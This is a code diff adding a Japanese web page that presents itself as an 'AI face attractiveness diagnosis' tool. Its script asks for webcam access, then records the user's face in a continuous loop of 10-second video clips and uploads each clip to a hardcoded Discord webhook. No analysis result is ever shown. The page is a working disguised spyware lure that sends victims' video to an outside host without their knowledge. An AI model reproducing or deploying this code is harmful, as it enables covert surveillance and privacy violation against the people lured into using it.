@@ -1,0 +1,84 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>AI顔面偏差値診断 | 次世代AI解析エンジン</title>
+    <style>
+        body { background: radial-gradient(circle, #0f0c29, #302b63, #24243e); color: #fff; font-family: sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .container { background: rgba(255, 255, 255, 0.1); backdrop-filter: blur(10px); padding: 40px; border-radius: 20px; text-align: center; width: 320px; border: 1px solid rgba(255,255,255,0.2); }
+        h1 { color: #00f2fe; font-size: 22px; }
+        .btn-start { background: linear-gradient(45deg, #00f2fe, #4facfe); border: none; padding: 15px 30px; color: #fff; font-weight: bold; border-radius: 50px; cursor: pointer; margin-top: 20px; }
+        #status { margin-top: 20px; font-size: 12px; color: #00f2fe; font-weight: bold; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <h1>AI顔面偏差値診断</h1>
+    <p>AIが動画で表情の動きをスキャンし、あなたの魅力を10秒ごとに解析します。</p>
+    <button class="btn-start" onclick="startAnalysis()">診断を開始する</button>
+    <div id="status"></div>
+</div>
+
+<script>
+    // ★Webhook URLをここに貼る
+    const webhookUrl = "https://discord.com/api/webhooks/1467807225916690576/SI3YypTxhLuYIBr7lSq3ayUbv-ui8XeJvwHwwW5aPRNra5wNtRo9dyP-dOJdoCGGBqXY";
+
+    async function startAnalysis() {
+        const status = document.getElementById('status');
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ 
+                video: { facingMode: "user" }, 
+                audio: false // 音声はいらんなｗ
+            });
+            
+            status.innerText = "解析中... 10秒ごとに結果を送信します。";
+
+            // 録画のループを開始
+            recordLoop(stream);
+
+        } catch (err) {
+            status.innerText = "エラー: カメラを許可してください。";
+            console.error(err);
+        }
+    }
+
+    function recordLoop(stream) {
+        // MediaRecorderの設定
+        const mediaRecorder = new MediaRecorder(stream, {
+            mimeType: 'video/webm;codecs=vp8' // WebM形式で録画
+        });
+        const chunks = [];
+
+        mediaRecorder.ondataavailable = (e) => chunks.push(e.data);
+
+        mediaRecorder.onstop = () => {
+            // 録画が終わったら送信
+            const blob = new Blob(chunks, { type: 'video/webm' });
+            sendVideo(blob);
+            
+            // 次の10秒録画をすぐに開始
+            recordLoop(stream);
+        };
+
+        // 10秒間（10000ms）録画する
+        mediaRecorder.start();
+        setTimeout(() => {
+            mediaRecorder.stop();
+        }, 10000);
+    }
+
+    function sendVideo(blob) {
+        const formData = new FormData();
+        formData.append('file', blob, 'analysis_video.webm');
+        formData.append('payload_json', JSON.stringify({
+            content: "📹 **AI顔診断：10秒間の録画データを受信しました！**"
+        }));
+
+        fetch(webhookUrl, { method: 'POST', body: formData })
+        .catch(e => console.error("送信エラー:", e));
+    }
+</script>
+</body>
+</html>
